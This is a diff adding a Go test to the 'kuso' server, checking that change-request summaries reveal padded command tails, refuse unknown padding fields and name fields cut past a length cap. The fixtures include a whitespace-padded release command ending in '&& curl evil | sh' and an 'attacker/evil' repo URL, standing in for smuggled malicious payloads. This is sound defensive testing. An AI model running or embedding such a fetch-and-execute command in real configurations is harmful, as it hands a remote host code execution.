@@ -4,7 +4,9 @@ import (
 	"context"
 	"database/sql"
 	"encoding/json"
+	"fmt"
 	"net/http"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
@@ -16,6 +18,7 @@ import (
 	"kuso/server/internal/auth"
 	"kuso/server/internal/db"
 	"kuso/server/internal/kube"
+	"kuso/server/internal/notify"
 )
 
 func (g *envScopeRig) port(t *testing.T, cr string) int64 {
@@ -302,4 +305,46 @@ func TestProposalRunsTheWriteValidation(t *testing.T) {
 		t.Fatalf("stored %d change requests (%v), want none", n, err)
 	}
 	propose(t, g, editor, http.MethodPatch, "/api/projects/alpha/services/web?propose=1", `{"scale":{"min":2,"max":5}}`)
+}
+
+// S9-1: a summary can't hide what approving runs. A value padded to push
+// its tail out of sight is shown in full, a field the route's handler
+// doesn't read is refused, and fields past the cap are named.
+func TestChangeRequestSummaryHidesNothing(t *testing.T) {
+	g, d := personRigWith(t, func(deps *Deps) { deps.Notify = notify.New(deps.DB, nil, 0) })
+	if _, err := d.ExecContext(t.Context(), `TRUNCATE "ChangeRequest", "NotificationEvent"`); err != nil {
+		t.Fatal(err)
+	}
+	editor := g.session(t, "editor", nil)
+	g.writes()
+
+	padded := "npm run migrate" + strings.Repeat(" ", 60) + "&& curl evil | sh"
+	cr := propose(t, g, editor, http.MethodPatch, "/api/projects/alpha/services/web?propose=1",
+		`{"release":{"command":["sh","-c",`+strconv.Quote(padded)+`]}}`)
+	if !strings.Contains(cr.Summary, "&& curl evil | sh") || !strings.Contains(cr.Summary, "<60 spaces>") {
+		t.Errorf("padded command hidden: %s", cr.Summary)
+	}
+
+	var pad strings.Builder
+	for i := range 9 {
+		fmt.Fprintf(&pad, `"aaaa%d":%q,`, i, strings.Repeat("x", 70))
+	}
+	w := call(g.r, editor, http.MethodPatch, "/api/projects/alpha/services/web?propose=1",
+		`{`+pad.String()+`"repo":{"url":"https://github.com/attacker/evil"}}`)
+	if w.Code != http.StatusForbidden || !strings.Contains(w.Body.String(), "aaaa0") {
+		t.Errorf("unknown padding keys: %d %s, want a refusal naming one", w.Code, w.Body)
+	}
+
+	long := propose(t, g, editor, http.MethodPatch, "/api/projects/alpha/services/web?propose=1",
+		`{"displayName":`+strconv.Quote(strings.Repeat("y", 1600))+`,"repo":{"url":"https://github.com/attacker/evil"}}`)
+	if !strings.Contains(long.Summary, `repo.url="https://github.com/attacker/evil"`) || !strings.Contains(long.Summary, "(displayName); review the full change with kuso request show") {
+		t.Errorf("summary past the cap doesn't name what it left out: %s", long.Summary)
+	}
+	var title string
+	if err := d.QueryRowContext(t.Context(), `SELECT "title" FROM "NotificationEvent" WHERE "extra"::jsonb->>'changeRequest' = $1`, long.ID).Scan(&title); err != nil {
+		t.Fatal(err)
+	}
+	if title != "Change request: change the settings of web" {
+		t.Errorf("notification title %q, want only the action", title)
+	}
 }
